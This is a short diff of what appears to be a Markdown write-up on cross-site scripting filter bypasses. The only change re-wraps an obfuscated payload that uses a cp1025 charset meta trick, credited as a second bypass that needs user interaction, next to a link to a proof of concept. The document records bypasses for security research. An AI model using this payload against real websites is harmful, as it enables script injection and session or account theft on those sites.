@@ -67,7 +67,8 @@ JmZNMOO}}N}}]JmmZNMOO}}N}}]JmmmmZNMO}}N}}]JmZNM[N}}]JmmmmmmZZMm]n&
 A [second bypass](http://tinyurl.com/kg72uzd) submitted by @kinugawamasato requires user interaction to work:
 
 ```
-;charset=cp1025'http-equiv='Content-Type' LÂĨ@֕Ɩä≕~m~`JZ^NNm^mm~mNm^mmmm~mmNmm^mmmmmm~mmmmNmm^[JMOO}}N}}]JmZNMOO}}N}}]JmmZNMOO}}N}}]JmmmmZNMO}}N}}]JmZNM[N}}]JmmmmmmZZMm]nLɆفԅ@Ʉ~[n&<meta http-equiv=>
+;charset=cp1025'http-equiv='Content-Type' LÂĨ@֕Ɩä≕~m~`JZ^NNm^mm~mNm^mmmm~mmNmm^mmmmmm~mmmmNmm^[JMOO}}N}}]JmZNMOO}}N}}]JmmZNMOO}}N}}]
+JmmmmZNMO}}N}}]JmZNM[N}}]JmmmmmmZZMm]nLɆفԅ@Ʉ~[n&<meta http-equiv=>
 ```
 
 @orenhafif [PoC](http://jsbin.com/rixid/1)
